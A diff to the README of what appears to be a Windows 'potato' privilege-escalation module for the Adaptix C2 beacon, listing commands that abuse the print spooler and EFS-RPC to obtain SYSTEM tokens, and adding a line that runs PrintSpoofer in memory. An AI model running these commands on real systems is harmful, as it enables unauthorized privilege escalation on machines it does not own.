@@ -45,6 +45,8 @@ potato token                      # spooler 触发 -> 直接把 SYSTEM 令牌塞
 potato run C:\Windows\System32\cmd.exe /c whoami   # spooler 触发 -> 以 SYSTEM 起进程
 potato efs                         # EFS-RPC 触发（EfsPotato 路线）-> 直接把 SYSTEM 令牌塞进会话
 potato efs cmd.exe /c whoami       # EFS-RPC 触发 -> 以 SYSTEM 起进程
+potato up PrintSpoofer -i          # 直接跑上游原生 EXE（内存加载，见 bin/upstream/README.md）
+
 ```
 
 ## 与 Adaptix beacon 的接口约定（逐条对齐本项目实现）
